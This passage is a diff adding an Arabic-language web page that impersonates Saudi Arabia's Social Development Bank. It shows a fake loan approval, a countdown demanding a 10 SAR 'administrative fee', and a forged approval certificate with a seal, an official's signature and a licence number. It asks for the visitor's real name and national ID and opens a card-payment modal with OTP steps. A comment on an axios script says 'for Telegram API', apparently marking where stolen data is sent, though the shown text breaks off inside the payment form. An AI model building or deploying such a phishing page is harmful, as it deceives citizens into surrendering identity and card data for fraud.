@@ -1,0 +1,1129 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>بوابة التمويل الموحدة | بنك التنمية الاجتماعية</title>
+    
+    <!-- Google Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@400;500;700;800&display=swap" rel="stylesheet">
+    
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            fontFamily: {
+              sans: ['Cairo', 'sans-serif'],
+              mono: ['JetBrains Mono', 'monospace'],
+            },
+            colors: {
+              'brand-blue': '#0A3254',
+              'brand-green': '#00B29E',
+              'brand-gold': '#D4AF37',
+            }
+          }
+        }
+      }
+    </script>
+    
+    <!-- Lucide Icons -->
+    <script src="https://unpkg.com/lucide@latest"></script>
+    
+    <!-- Alpine.js -->
+    <script defer src="https://cdn.jsdelivr.net/npm/alpinejs@3.x.x/dist/cdn.min.js"></script>
+    
+    <!-- Axios for Telegram API -->
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.6.0/dist/axios.min.js"></script>
+    
+    <style>
+      body {
+        font-family: 'Cairo', sans-serif;
+      }
+      [x-cloak] { display: none !important; }
+      
+      input[type="range"]::-webkit-slider-thumb {
+        -webkit-appearance: none;
+        appearance: none;
+        width: 18px;
+        height: 18px;
+        border-radius: 50%;
+        background: #00B29E;
+        cursor: pointer;
+        border: 2px solid white;
+        box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+        transition: transform 0.1s ease;
+      }
+      input[type="range"]::-webkit-slider-thumb:hover {
+        transform: scale(1.2);
+      }
+      
+      @media print {
+        body {
+          background: white !important;
+          color: black !important;
+        }
+        .no-print, header, footer, #pending-notice-banner, #success-notice-banner, #sdb-faqs, #profile-customizer-card {
+          display: none !important;
+        }
+        #official-approval-card {
+          border: 2px solid #E5E7EB !important;
+          box-shadow: none !important;
+          position: absolute;
+          left: 0;
+          top: 0;
+          width: 100%;
+          margin: 0 !important;
+          padding: 20px !important;
+        }
+      }
+      
+      .spinner {
+        animation: spin 1s linear infinite;
+      }
+      @keyframes spin {
+        from { transform: rotate(0deg); }
+        to { transform: rotate(360deg); }
+      }
+    </style>
+  </head>
+  <body class="bg-gray-50/50 text-gray-900 leading-normal antialiased pb-16" x-data="sdbApp">">
+    
+    <!-- 1. National Unified Access Banner -->
+    <div class="bg-[#0A3254] text-white text-[11px] py-1 px-4 border-b border-white/10 no-print">
+      <div class="max-w-7xl mx-auto flex justify-between items-center">
+        <div class="flex items-center gap-3">
+          <span class="flex items-center gap-1 text-emerald-400 font-bold">
+            <span class="w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse"></span>
+            بوابة حكومية موثقة
+          </span>
+          <span class="text-gray-300">|</span>
+          <span class="text-gray-300 flex items-center gap-1 font-sans">
+            <i data-lucide="lock" class="w-3 h-3 text-emerald-400"></i>
+            ربط مباشر عبر النفاذ الوطني الموحد (نفاذ)
+          </span>
+        </div>
+      </div>
+    </div>
+
+    <!-- 2. Main Executive Header -->
+    <header class="bg-white border-b border-gray-100 shadow-sm sticky top-0 z-30 no-print">
+      <div class="max-w-7xl mx-auto px-4 md:px-6 py-4 flex flex-col sm:flex-row justify-between items-center gap-4">
+        
+        <div class="flex items-center gap-3 select-none">
+          <svg class="w-12 h-12 flex-shrink-0" viewBox="0 0 160 160" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <defs>
+              <linearGradient id="sdbHookGrad" x1="20" y1="120" x2="110" y2="40" gradientUnits="userSpaceOnUse">
+                <stop offset="0%" stop-color="#0079A5" />
+                <stop offset="60%" stop-color="#00A0A3" />
+                <stop offset="100%" stop-color="#00B29E" />
+              </linearGradient>
+              <linearGradient id="sdbLeavesGrad" x1="92" y1="92" x2="150" y2="28" gradientUnits="userSpaceOnUse">
+                <stop offset="0%" stop-color="#00B29E" />
+                <stop offset="50%" stop-color="#69BE50" />
+                <stop offset="100%" stop-color="#8CC63F" />
+              </linearGradient>
+            </defs>
+            <path d="M110 82 C110 105 92 125 65 125 C38 125 20 105 20 82 C20 58 38 38 65 38 L65 58 C48 58 40 68 40 82 C40 98 52 110 65 110 C78 110 90 98 90 82 C90 72 85 66 75 66 C65 66 60 72 60 82" stroke="url(#sdbHookGrad)" stroke-width="15" stroke-linecap="round" stroke-linejoin="round" />
+            <path d="M92 92 C92 78 104 66 118 66 C132 66 132 78 132 92 C132 106 120 118 106 118 C92 118 92 106 92 92 Z" fill="url(#sdbLeavesGrad)" />
+            <path d="M108 68 C108 54 120 42 134 42 C148 42 148 54 148 68 C148 82 136 94 122 94 C108 94 108 82 108 68 Z" fill="url(#sdbLeavesGrad)" />
+            <path d="M124 44 C124 30 136 18 150 18 C164 18 164 30 164 44 C164 58 152 70 138 70 C124 70 124 58 124 44 Z" fill="url(#sdbLeavesGrad)" />
+          </svg>
+          <div class="flex flex-col text-right justify-center">
+            <span class="text-lg font-bold leading-tight text-[#4D4D4F]">بنك التنمية الاجتماعية</span>
+            <span class="text-[9px] tracking-[0.12em] font-bold font-sans uppercase leading-none text-[#808285]">Social Development Bank</span>
+          </div>
+        </div>
+        
+        <div class="flex items-center gap-3">
+          <div class="bg-teal-50 border border-teal-100 rounded-2xl py-1.5 px-3 flex items-center gap-2">
+            <i data-lucide="shield-check" class="w-5 h-5 text-brand-green"></i>
+            <div class="text-right">
+              <p class="text-[10px] font-bold text-brand-green leading-none">التحقق الوطني الآمن</p>
+              <p class="text-xs font-black text-brand-blue leading-none mt-1">نشط ومترابط</p>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-2.5 bg-gray-50 border border-gray-100 py-1 px-3 rounded-2xl">
+            <div class="w-8 h-8 rounded-full bg-brand-blue flex items-center justify-center text-white font-bold text-xs" x-text="beneficiary.name.charAt(0)">
+              ع
+            </div>
+            <div class="text-right hidden sm:block">
+              <p class="text-[10px] font-bold text-gray-500 leading-none">المستفيد</p>
+              <p class="text-xs font-extrabold text-brand-blue leading-none mt-1 max-w-[120px] truncate" x-text="beneficiary.name">عزيزي العميل</p>
+            </div>
+          </div>
+        </div>
+      </div>
+    </header>
+
+    <!-- Main Content Area -->
+    <main class="flex-grow max-w-7xl w-full mx-auto px-4 md:px-6 pt-6 space-y-6">
+
+      <!-- Stepper -->
+      <div class="bg-white rounded-3xl border border-gray-100 shadow-sm p-4 md:p-6 no-print">
+        <div class="grid grid-cols-2 md:grid-cols-4 gap-4 md:gap-2">
+          
+          <div class="flex items-center gap-3 border-l border-gray-100 pl-2">
+            <div class="w-10 h-10 rounded-full bg-emerald-50 border border-emerald-100 flex items-center justify-center text-emerald-600">
+              <i data-lucide="check" class="w-5 h-5"></i>
+            </div>
+            <div class="text-right">
+              <p class="text-[10px] text-gray-400 font-bold leading-none">الخطوة الأولى</p>
+              <p class="text-xs font-black text-emerald-800 leading-none mt-1">دراسة الائتمان والطلب</p>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-3 border-l border-gray-100 pl-2">
+            <div class="w-10 h-10 rounded-full bg-emerald-50 border border-emerald-100 flex items-center justify-center text-emerald-600">
+              <i data-lucide="check" class="w-5 h-5"></i>
+            </div>
+            <div class="text-right">
+              <p class="text-[10px] text-gray-400 font-bold leading-none">الخطوة الثانية</p>
+              <p class="text-xs font-black text-emerald-800 leading-none mt-1">صدور الموافقة المبدئية</p>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-3 md:border-l border-gray-100 md:pl-2">
+            <div class="w-10 h-10 rounded-full flex items-center justify-center font-bold font-mono text-sm"
+                 :class="payment.isPaid ? 'bg-emerald-50 border border-emerald-100 text-emerald-600' : 'bg-amber-100/60 border-2 border-amber-500 text-amber-600 animate-pulse'">
+              <template x-if="payment.isPaid">
+                <i data-lucide="check" class="w-5 h-5"></i>
+              </template>
+              <template x-if="!payment.isPaid">
+                <span>03</span>
+              </template>
+            </div>
+            <div class="text-right">
+              <p class="text-[10px] text-gray-400 font-bold leading-none">الخطوة الثالثة</p>
+              <p class="text-xs font-black leading-none mt-1" :class="payment.isPaid ? 'text-emerald-800' : 'text-amber-600'">
+                <span x-text="payment.isPaid ? 'تم سداد الرسوم بنجاح' : 'سداد الرسوم الإدارية'">سداد الرسوم الإدارية</span>
+              </p>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-3">
+            <div class="w-10 h-10 rounded-full flex items-center justify-center font-bold font-mono text-sm"
+                 :class="payment.isPaid ? 'bg-brand-green/15 border-2 border-brand-green text-brand-green animate-bounce' : 'bg-gray-100 text-gray-400'">
+              04
+            </div>
+            <div class="text-right">
+              <p class="text-[10px] text-gray-400 font-bold leading-none">الخطوة الرابعة</p>
+              <p class="text-xs font-black leading-none mt-1" :class="payment.isPaid ? 'text-brand-blue font-extrabold' : 'text-gray-400'">
+                صرف ودفع التمويل لآيبانك
+              </p>
+            </div>
+          </div>
+
+        </div>
+      </div>
+
+      <!-- Warning / Success Banner -->
+      <div class="no-print">
+        <!-- Pending -->
+        <div id="pending-notice-banner" x-show="!payment.isPaid" x-transition:enter="transition ease-out duration-300" x-transition:enter-start="opacity-0 -translate-y-2" class="bg-amber-50/70 border-2 border-amber-500/20 rounded-3xl p-6 md:p-8 flex flex-col md:flex-row gap-5 items-center justify-between shadow-md">
+          <div class="flex items-start gap-4 text-right">
+            <div class="p-3.5 bg-amber-500/15 rounded-2xl text-amber-600 flex-shrink-0">
+              <i data-lucide="alert-triangle" class="w-8 h-8"></i>
+            </div>
+            <div class="space-y-2">
+              <h2 class="text-lg md:text-xl font-black text-brand-blue">تنبيه هام ومستعجل بسداد المستحقات الإدارية</h2>
+              <p class="text-sm md:text-base text-gray-700 font-medium leading-relaxed">
+                عزيزي العميل، <span class="font-extrabold text-brand-blue" x-text="beneficiary.name">عزيزي العميل</span>، تم الموافقة على طلبك للتمويل رقم <span class="font-mono font-bold bg-white px-2 py-0.5 rounded border border-gray-100" x-text="beneficiary.applicationNumber">SDB-98421-2026</span>. يجب عليك تسديد الرسوم الإدارية وقدرها <span class="text-brand-green font-extrabold text-lg md:text-xl font-mono">10.00 ر.س</span> لإصدار وثيقة التمويل وبدء صرف الدفعات مباشرة.
+              </p>
+              <p class="text-xs text-gray-500 font-sans">
+                * المهلة المتبقية للسداد لتفادي إلغاء الطلب آلياً بموجب توجيهات الائتمان هي: <span class="font-bold text-red-600 font-mono">29 ساعة و 42 دقيقة</span>.
+              </p>
+            </div>
+          </div>
+
+          <button @click="openPayment()" class="w-full md:w-auto px-8 py-4 bg-brand-green hover:bg-emerald-600 text-white font-extrabold text-base md:text-lg rounded-2xl transition-all shadow-lg shadow-brand-green/20 hover:shadow-brand-green/35 hover:-translate-y-0.5 flex items-center justify-center gap-3 flex-shrink-0">
+            <i data-lucide="credit-card" class="w-5 h-5"></i>
+            <span>متابعة الإجراءات وسداد الرسوم</span>
+          </button>
+        </div>
+
+        <!-- Success -->
+        <div id="success-notice-banner" x-show="payment.isPaid" x-cloak x-transition:enter="transition ease-out duration-300" x-transition:enter-start="opacity-0 -translate-y-2" class="bg-emerald-50 border-2 border-emerald-500/20 rounded-3xl p-6 md:p-8 flex flex-col md:flex-row gap-5 items-center justify-between shadow-md text-right">
+          <div class="flex items-start gap-4">
+            <div class="p-3 bg-emerald-500 rounded-2xl text-white flex-shrink-0">
+              <i data-lucide="check" class="w-8 h-8"></i>
+            </div>
+            <div class="space-y-1.5">
+              <h2 class="text-lg md:text-xl font-black text-emerald-950">تم سداد الرسوم بنجاح وتفعيل وثيقة التمويل!</h2>
+              <p class="text-sm text-emerald-900 leading-relaxed">
+                شكراً لك عزيزي العميل، <span class="font-extrabold text-brand-blue" x-text="beneficiary.name">عزيزي العميل</span>. تم استلام الرسوم الإدارية بمبلغ <span class="font-black font-mono">10.00 ر.س</span> بنجاح وتوثيق وثيقة التمويل الإلكترونية بالرقم الموحد <span class="font-bold font-mono" x-text="payment.transactionId">TXN-0000</span>.
+              </p>
+              <div class="flex flex-wrap gap-x-4 gap-y-1 items-center text-xs text-emerald-700 font-sans font-medium">
+                <span class="flex items-center gap-1"><i data-lucide="clock" class="w-3.5 h-3.5"></i> وقت السداد: <span x-text="payment.paymentDate"></span></span>
+                <span class="hidden sm:inline">|</span>
+                <span class="flex items-center gap-1"><i data-lucide="building" class="w-3.5 h-3.5"></i> البنك المستلم: بنك التنمية الاجتماعية سداد آمن</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="flex gap-2 w-full md:w-auto">
+            <button @click="window.print()" class="flex-1 md:flex-none px-5 py-3 bg-white hover:bg-gray-50 text-gray-700 border border-gray-200 font-bold text-sm rounded-xl transition-all flex items-center justify-center gap-2">
+              <i data-lucide="printer" class="w-4 h-4"></i>
+              <span>طباعة الإيصال</span>
+            </button>
+            <div @click="alert('جاري تجهيز العقد بصيغة PDF للتحميل الآمن...')" class="flex-1 md:flex-none px-5 py-3 bg-emerald-600 hover:bg-emerald-700 text-white font-bold text-sm rounded-xl transition-all flex items-center justify-center gap-2 cursor-pointer shadow shadow-emerald-600/10">
+              <i data-lucide="download" class="w-4 h-4"></i>
+              <span>تحميل العقد الرقمي</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      <!-- Profile & Official Document -->
+<div class="max-w-4xl mx-auto space-y-6">
+    
+    <!-- Profile Customizer -->
+    <div id="profile-customizer-card" class="bg-white rounded-3xl border border-gray-100 shadow-sm p-6 relative no-print">
+      <div class="flex justify-between items-center mb-4">
+        <div class="flex items-center gap-2">
+          <i data-lucide="user" class="w-5 h-5 text-brand-blue"></i>
+          <h3 class="font-bold text-brand-blue text-base">تخصيص معلومات المستفيد (اختياري للتجربة)</h3>
+        </div>
+        <div>
+          <button x-show="!isEditingProfile" @click="editProfile()" class="text-xs font-bold text-brand-green hover:text-emerald-700 bg-teal-50 hover:bg-teal-100/70 px-3 py-1.5 rounded-xl transition-colors flex items-center gap-1">
+            <i data-lucide="edit-3" class="w-3 h-3"></i>
+            تعديل البيانات
+          </button>
+          <div class="flex gap-2" x-show="isEditingProfile" x-cloak>
+            <button @click="saveProfile()" class="text-xs font-bold text-white bg-brand-green hover:bg-emerald-600 px-3 py-1.5 rounded-xl transition-colors flex items-center gap-1">
+              <i data-lucide="save" class="w-3 h-3"></i>
+              حفظ
+            </button>
+            <button @click="isEditingProfile = false" class="text-xs font-bold text-gray-500 bg-gray-100 hover:bg-gray-200 px-3 py-1.5 rounded-xl transition-colors">
+              إلغاء
+            </button>
+          </div>
+        </div>
+      </div>
+
+      <div x-show="isEditingProfile" x-cloak class="grid grid-cols-1 md:grid-cols-2 gap-4 mt-3">
+        <div class="space-y-1.5">
+          <label class="text-xs font-bold text-gray-500">اسم المستفيد الكامل</label>
+          <input type="text" x-model="tempProfile.name" class="w-full px-3 py-2 border border-gray-200 rounded-xl text-sm text-right outline-none focus:border-brand-green" />
+        </div>
+        <div class="space-y-1.5">
+          <label class="text-xs font-bold text-gray-500">رقم الهوية الوطنية</label>
+          <input type="text" maxlength="10" x-model="tempProfile.nationalId" @input="tempProfile.nationalId = tempProfile.nationalId.replace(/\D/g, '')" class="w-full px-3 py-2 border border-gray-200 rounded-xl text-sm font-mono text-right outline-none focus:border-brand-green" />
+        </div>
+      </div>
+      
+      <p x-show="!isEditingProfile" class="text-xs text-gray-500 leading-relaxed">
+        يمكنك النقر على زر تعديل البيانات لإدخال اسمك ورقم هويتك الحقيقي لكي ينعكس تلقائياً على شهادة التمويل الرسمية.
+      </p>
+    </div>
+
+    <!-- Official Document -->
+    <div id="official-approval-card" class="bg-white rounded-3xl border border-gray-100 shadow-xl overflow-hidden relative">
+      
+      <div class="h-2 bg-gradient-to-r from-brand-blue via-brand-gold to-brand-green"></div>
+      
+      <div class="p-6 md:p-8 space-y-6">
+        
+        <!-- Cert Header -->
+        <div class="flex flex-col sm:flex-row justify-between items-start sm:items-center border-b border-gray-100 pb-6 gap-4">
+          <div class="flex items-center gap-3 select-none">
+            <svg class="w-12 h-12 flex-shrink-0" viewBox="0 0 160 160" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <path d="M110 82 C110 105 92 125 65 125 C38 125 20 105 20 82 C20 58 38 38 65 38 L65 58 C48 58 40 68 40 82 C40 98 52 110 65 110 C78 110 90 98 90 82 C90 72 85 66 75 66 C65 66 60 72 60 82" stroke="url(#sdbHookGrad)" stroke-width="15" stroke-linecap="round" stroke-linejoin="round" />
+              <path d="M92 92 C92 78 104 66 118 66 C132 66 132 78 132 92 C132 106 120 118 106 118 C92 118 92 106 92 92 Z" fill="url(#sdbLeavesGrad)" />
+              <path d="M108 68 C108 54 120 42 134 42 C148 42 148 54 148 68 C148 82 136 94 122 94 C108 94 108 82 108 68 Z" fill="url(#sdbLeavesGrad)" />
+              <path d="M124 44 C124 30 136 18 150 18 C164 18 164 30 164 44 C164 58 152 70 138 70 C124 70 124 58 124 44 Z" fill="url(#sdbLeavesGrad)" />
+            </svg>
+            <div class="flex flex-col text-right justify-center">
+              <span class="text-base md:text-lg font-bold leading-tight text-[#4D4D4F]">بنك التنمية الاجتماعية</span>
+              <span class="text-[8px] md:text-[9px] tracking-[0.12em] font-bold font-sans uppercase leading-none text-[#808285]">Social Development Bank</span>
+            </div>
+          </div>
+
+          <div class="text-right sm:text-left space-y-1 font-mono text-xs text-gray-400">
+            <div>الرقم الموحد: <span class="font-bold text-gray-600" x-text="beneficiary.applicationNumber">SDB-98421-2026</span></div>
+            <div>التاريخ: <span class="font-bold text-gray-600" x-text="beneficiary.submissionDate">2026-06-28</span></div>
+            <div>الحالة: <span class="font-bold text-emerald-600 bg-emerald-50 px-2 py-0.5 rounded-full">موافق عليه ومثبت</span></div>
+          </div>
+        </div>
+
+        <!-- Main Body -->
+        <div class="space-y-4">
+          <div class="text-center font-extrabold text-base md:text-lg text-brand-blue underline underline-offset-8 decoration-brand-gold">
+            وثيقة الموافقة الائتمانية والقرار الإداري الرقمي
+          </div>
+
+          <p class="text-sm text-gray-700 leading-relaxed text-justify mt-4">
+            بناءً على الصلاحيات المخولة نظاماً وبموجب تنظيمات التمويل الاجتماعي والمهني المعمول بها في بنك التنمية الاجتماعية بالمملكة العربية السعودية، فقد أصدرت اللجنة العليا للائتمان قرار الموافقة الائتمانية المبدئية لصرف ميزانية التمويل الموضحة تفاصيلها أدناه لصالح العميل صاحب الهوية الوطنية المثبتة طيه بعد التحقق من الأهلية والمطابقة الرسمية:
+          </p>
+
+          <!-- Payment warning -->
+          <div class="p-4 bg-amber-50/50 border border-brand-gold/20 rounded-2xl text-xs space-y-2 text-brand-blue/90 leading-relaxed">
+            <span class="font-black text-brand-gold text-sm block">📌 شروط تفعيل صرف القرار:</span>
+            <span>بموجب قرار الائتمان رقم SDB-SEC-2026، يتوقف البدء في تحويل مبلغ التمويل المقدر إلى آيبان المستفيد على تفعيل سداد الرسوم الإدارية للتنظيم ومطابقة الهوية البيومترية عبر نفاذ الوطني الموحد لمنع الانتحال والتحايل الائتماني.</span>
+          </div>
+        </div>
+
+        <!-- Signatures -->
+        <div class="flex justify-between items-center pt-6 border-t border-gray-100 gap-6">
+          <div class="relative flex items-center justify-center">
+            <div class="w-24 h-24 rounded-full border-4 border-teal-600/30 border-dashed flex items-center justify-center p-1 text-center select-none rotate-12">
+              <div class="w-full h-full rounded-full border-2 border-teal-600/40 flex flex-col justify-center items-center text-[8px] font-black text-brand-green/80">
+                <span>بنك التنمية</span>
+                <span>الاجتماعية</span>
+                <span class="text-[6px] font-mono tracking-widest text-teal-800">SDB SEAL</span>
+                <span class="text-[7px]">اللجنة العليا</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="text-left space-y-1">
+            <p class="text-[10px] text-gray-400 font-bold uppercase leading-none">توقيع واعتماد القرار الإداري</p>
+            <p class="text-xs font-black text-brand-blue leading-tight mt-1.5">م. إبراهيم بن محمد بن فهد</p>
+            <p class="text-[9px] text-gray-500 font-semibold leading-none">مدير الإدارة العامة للموافقات الائتمانية</p>
+            <div class="h-6 w-28 bg-gradient-to-r from-transparent via-teal-900/10 to-transparent rounded border-b border-dashed border-teal-700/20 text-center text-teal-700 font-mono text-[9px] italic flex items-center justify-center">
+              ibrahim_Approved2026
+            </div>
+          </div>
+        </div>
+
+      </div>
+
+      <div class="bg-gray-50 px-6 py-4 border-t border-gray-100 flex justify-between items-center text-[10px] text-gray-400">
+        <span class="flex items-center gap-1 font-sans">
+          <i data-lucide="shield-check" class="w-4 h-4 text-emerald-500"></i>
+          رقم ترخيص البنك المركزي (ساما) ب-010-82-429
+        </span>
+        <span class="font-mono">SDB Portal ver 12.4.9</span>
+      </div>
+
+    </div>
+
+</div>
+  <!-- FAQs -->
+  <section id="sdb-faqs" class="bg-white rounded-3xl border border-gray-100 shadow-sm p-6 md:p-8 space-y-6 no-print">
+    <div class="flex items-center gap-3">
+      <div class="p-3 bg-teal-50 rounded-2xl text-brand-green">
+        <i data-lucide="help-circle" class="w-6 h-6"></i>
+      </div>
+      <div>
+        <h3 class="text-lg font-extrabold text-brand-blue">الأسئلة الشائعة حول تمويلات بنك التنمية الاجتماعية</h3>
+        <p class="text-xs text-gray-500">كل ما تحتاج لمعرفته حول قرار الموافقة وسداد الرسوم الإدارية المقررة</p>
+      </div>
+    </div>
+
+    <div class="space-y-3">
+      <template x-for="(faq, idx) in faqs" :key="idx">
+        <div class="border border-gray-100 rounded-2xl overflow-hidden transition-all duration-200">
+          <button @click="expandedFaq = expandedFaq === idx ? null : idx" class="w-full flex justify-between items-center p-4 text-right hover:bg-gray-50/50 transition-colors">
+            <span class="text-sm font-black text-brand-blue leading-snug" x-text="faq.q"></span>
+            <span>
+              <i data-lucide="chevron-down" class="w-4 h-4 text-gray-400 transition-transform duration-200" :class="expandedFaq === idx ? 'rotate-180 text-brand-green' : ''"></i>
+            </span>
+          </button>
+          
+          <div x-show="expandedFaq === idx" x-collapse x-cloak class="bg-gray-50/40 border-t border-gray-50">
+            <p class="p-4 text-xs md:text-sm text-gray-600 leading-relaxed font-sans font-medium text-justify" x-text="faq.a"></p>
+          </div>
+        </div>
+      </template>
+    </div>
+  </section>
+
+</main>
+<!-- Footer -->
+<footer class="bg-brand-blue text-white mt-16 pt-12 pb-8 border-t-4 border-brand-green relative overflow-hidden no-print">
+  <div class="absolute top-0 right-0 w-96 h-96 bg-brand-green/5 rounded-full blur-3xl -mr-48 -mt-48"></div>
+  <div class="absolute bottom-0 left-0 w-96 h-96 bg-emerald-500/5 rounded-full blur-3xl -ml-48 -mb-48"></div>
+
+  <div class="max-w-7xl mx-auto px-4 md:px-6 relative z-10 space-y-10">
+    <div class="grid grid-cols-1 md:grid-cols-12 gap-8 items-start">
+      
+      <div class="md:col-span-5 space-y-4">
+        <div class="flex items-center gap-3 select-none">
+          <svg class="w-12 h-12 flex-shrink-0" viewBox="0 0 160 160" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M110 82 C110 105 92 125 65 125 C38 125 20 105 20 82 C20 58 38 38 65 38 L65 58 C48 58 40 68 40 82 C40 98 52 110 65 110 C78 110 90 98 90 82 C90 72 85 66 75 66 C65 66 60 72 60 82" stroke="#FFFFFF" stroke-width="15" stroke-linecap="round" stroke-linejoin="round" />
+            <path d="M92 92 C92 78 104 66 118 66 C132 66 132 78 132 92 C132 106 120 118 106 118 C92 118 92 106 92 92 Z" fill="#FFFFFF" />
+            <path d="M108 68 C108 54 120 42 134 42 C148 42 148 54 148 68 C148 82 136 94 122 94 C108 94 108 82 108 68 Z" fill="#FFFFFF" />
+            <path d="M124 44 C124 30 136 18 150 18 C164 18 164 30 164 44 C164 58 152 70 138 70 C124 70 124 58 124 44 Z" fill="#FFFFFF" />
+          </svg>
+          <div class="flex flex-col text-right justify-center">
+            <span class="text-lg font-bold leading-tight text-white">بنك التنمية الاجتماعية</span>
+            <span class="text-[9px] tracking-[0.12em] font-bold font-sans uppercase leading-none text-emerald-100">Social Development Bank</span>
+          </div>
+        </div>
+        <p class="text-xs text-teal-100/70 leading-relaxed text-justify max-w-sm font-sans mt-3">
+          بنك التنمية الاجتماعية هو شريكك الاستراتيجي في بناء مستقبلك المالي والمهني، بتقديم قروض اجتماعية وتمويلات تنموية ميسرة بلا هوامش ربح لدعم المواطنين وأسرهم في كافة أنحاء المملكة العربية السعودية.
+        </p>
+        
+        <div class="flex items-center gap-3 border-t border-white/10 pt-4 mt-2 max-w-sm">
+          <div class="flex flex-col text-right">
+            <span class="text-[9px] font-bold text-gray-400">رؤية المملكة العربية السعودية</span>
+            <span class="text-xs font-black text-brand-gold font-sans uppercase">VISION 2030</span>
+          </div>
+          <div class="text-[10px] text-teal-100/60 leading-tight border-r border-white/20 pr-3 font-sans">
+            مساهمون في تحقيق أهداف الرؤية لتمكين الفرد والأسرة والمجتمع والعمل الحر.
+          </div>
+        </div>
+      </div>
+
+      <div class="md:col-span-4 space-y-3">
+        <h4 class="text-xs font-bold text-brand-gold uppercase tracking-wider">أنظمة المدفوعات والشركاء الحكوميين</h4>
+        <div class="grid grid-cols-2 gap-x-4 gap-y-2 text-xs text-teal-100/80 font-sans">
+          <a href="#" class="hover:text-white transition-colors">منصة نفاذ الموحد</a>
+          <a href="#" class="hover:text-white transition-colors">مؤسسة البريد السعودي</a>
+          <a href="#" class="hover:text-white transition-colors">البنك المركزي (ساما)</a>
+          <a href="#" class="hover:text-white transition-colors">منصة سداد للمدفوعات</a>
+          <a href="#" class="hover:text-white transition-colors">بوابة خدمات المستفيدين</a>
+          <a href="#" class="hover:text-white transition-colors">هيئة الأمن السيبراني</a>
+        </div>
+      </div>
+
+      <div class="md:col-span-3 space-y-4 text-right">
+        <h4 class="text-xs font-bold text-brand-gold uppercase tracking-wider">الاتصال والدعم الفني المباشر</h4>
+        <div class="space-y-3 text-xs font-sans">
+          <div class="flex items-center gap-2.5">
+            <i data-lucide="phone" class="w-4 h-4 text-brand-green flex-shrink-0"></i>
+            <div>
+              <p class="text-[9px] text-teal-100/60 leading-none">الرقم الموحد الموثق</p>
+              <a href="tel:199099" class="font-black text-sm text-white font-mono leading-none mt-1 inline-block">199099</a>
+            </div>
+          </div>
+          <div class="flex items-start gap-2.5">
+            <i data-lucide="calendar" class="w-4 h-4 text-brand-green flex-shrink-0 mt-0.5"></i>
+            <div>
+              <p class="text-[9px] text-teal-100/60 leading-none">أوقات العمل لخدمة العملاء</p>
+              <p class="font-semibold text-white leading-normal mt-1 text-[11px]">من الأحد إلى الخميس - 8:00 ص إلى 4:00 م</p>
+            </div>
+          </div>
+        </div>
+      </div>
+
+    </div>
+
+    <div class="border-t border-white/10 pt-6 flex flex-col sm:flex-row justify-between items-center gap-4 text-[10px] text-teal-100/50 text-center font-sans">
+      <p>© 2026 بنك التنمية الاجتماعية. جميع الحقوق محفوظة لوزارة الموارد البشرية والتنمية الاجتماعية بالمملكة العربية السعودية.</p>
+      <div class="flex gap-4">
+        <a href="#" class="hover:text-white transition-colors">شروط الاستخدام</a>
+        <span>•</span>
+        <a href="#" class="hover:text-white transition-colors">سياسة الخصوصية وحماية البيانات</a>
+      </div>
+    </div>
+  </div>
+</footer>
+    <!-- Payment Modal -->
+    <div id="payment-gateway-modal" x-show="isPaymentOpen" x-cloak class="fixed inset-0 z-50 flex items-center justify-center p-4 bg-black/60 backdrop-blur-sm no-print" x-transition:enter="transition ease-out duration-200" x-transition:enter-start="opacity-0" x-transition:leave="transition ease-in duration-150">
+      
+      <div class="relative w-full max-w-lg bg-white rounded-3xl shadow-2xl overflow-hidden text-right flex flex-col max-h-[90vh]" @click.outside="isPaymentOpen = false" x-transition:enter="transition ease-out duration-300" x-transition:enter-start="opacity-0 scale-95 translate-y-4" x-transition:leave="transition ease-in duration-200">
+        
+        <!-- Header -->
+        <div class="flex justify-between items-center px-6 py-4 bg-gradient-to-r from-brand-blue to-teal-950 text-white">
+          <div class="flex items-center gap-2">
+            <i data-lucide="lock" class="w-5 h-5 text-brand-green"></i>
+            <div>
+              <h3 class="font-extrabold text-base md:text-lg">بوابة الدفع الآمن الموحدة</h3>
+              <p class="text-[10px] text-teal-100/80">بنك التنمية الاجتماعية - تشفير SSL 256-bit</p>
+            </div>
+          </div>
+          <button @click="isPaymentOpen = false" class="p-1.5 hover:bg-white/10 rounded-full transition-colors">
+            <i data-lucide="x" class="w-5 h-5"></i>
+          </button>
+        </div>
+
+        <!-- Amount bar -->
+        <div class="bg-teal-50 px-6 py-3 border-b border-gray-100 flex justify-between items-center">
+          <span class="text-xs font-bold text-gray-500">المبلغ الإجمالي المستحق:</span>
+          <span class="text-lg font-black text-brand-blue font-mono">10.00 ر.س</span>
+        </div>
+
+        <!-- Content -->
+        <div class="p-6 overflow-y-auto flex-1 space-y-6">
+          
+          <!-- Payment Form -->
+          <div x-show="!payShowOtp && !showWaiting && !showSuccess">
+            <div class="space-y-6">
+              
+              <div class="space-y-3">
+                <p class="text-xs font-bold text-gray-500 mr-1">اختر وسيلة الدفع:</p>
+                <div class="grid grid-cols-3 gap-2">
+                  <button type="button" @click="paymentMethod = 'mada'; payCardNumber = ''; payErrors = {}" :class="paymentMethod === 'mada' ? 'border-brand-green bg-teal-50/20 shadow-md shadow-brand-green/5' : 'border-gray-100 hover:border-gray-200 hover:bg-gray-50/50'" class="flex flex-col items-center justify-between p-2.5 h-20 rounded-2xl border-2 transition-all cursor-pointer">
+                    <div class="flex-1 flex items-center justify-center w-full">
+                      <svg class="h-4" viewBox="0 0 400 180" fill="none" xmlns="http://www.w3.org/2000/svg">
